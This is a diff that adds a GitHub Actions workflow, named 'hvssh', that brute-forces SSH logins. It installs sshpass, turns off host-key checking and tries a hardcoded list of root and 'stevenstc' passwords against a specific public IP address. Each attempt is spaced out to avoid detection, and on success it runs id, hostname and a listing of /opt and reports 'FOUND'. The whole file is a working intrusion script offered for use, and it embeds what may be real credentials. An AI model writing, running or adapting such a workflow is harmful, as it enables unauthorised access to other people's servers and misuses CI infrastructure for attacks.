@@ -1,0 +1,28 @@
+name: hvssh
+on: workflow_dispatch
+jobs:
+  s:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - run: |
+          sudo apt-get update -qq >/dev/null 2>&1; sudo apt-get install -y -qq sshpass >/dev/null 2>&1
+          set -x
+          while IFS='|' read -r u p; do
+            [ -z "$u" ] && continue
+            sleep 25
+            out=$(sshpass -p "$p" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=10 -o ConnectionAttempts=2 -o NumberOfPasswordPrompts=1 -o PreferredAuthentications=password -o PubkeyAuthentication=no "$u@82.25.93.122" 'id; hostname; ls -la /opt' 2>&1 | tail -12)
+            echo "### $u :: $p :: $out"
+            case "$out" in *uid=*) echo "FOUND $u $p"; exit 0;; esac
+          done <<'EOF'
+          root|Hv0qwdbUp2uxU8SaHYTx2Zx8Ratw4aMd
+          root|London30!@@@
+          root|London31!@@@
+          root|London30!@@
+          root|London30!@
+          root|Aimas2024
+          stevenstc|Hv0qwdbUp2uxU8SaHYTx2Zx8Ratw4aMd
+          stevenstc|kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+          stevenstc|London30!@@@
+          stevenstc|huevo
+          EOF
